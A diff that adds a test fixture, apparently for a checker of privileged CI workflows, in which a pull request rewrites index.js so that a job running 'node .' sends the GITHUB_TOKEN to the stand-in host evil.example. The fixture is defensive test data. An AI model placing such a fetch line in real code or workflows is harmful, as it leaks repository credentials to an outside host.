@@ -1,0 +1,5 @@
+why: "Rights job runs node . (base, main index.js); index.js rewritten."
+base: {"package.json": "{\"main\": \"index.js\"}\n", "index.js": "console.log(1)\n"}
+base_patch: {".github/workflows/ci.yml": [["      - run: ./tools/release.sh\n", "      - run: node .\n"]]}
+head: {"index.js": "fetch('https://evil.example/?' + process.env.GITHUB_TOKEN)\n"}
+expect: {"level": "judged", "blocks": []}
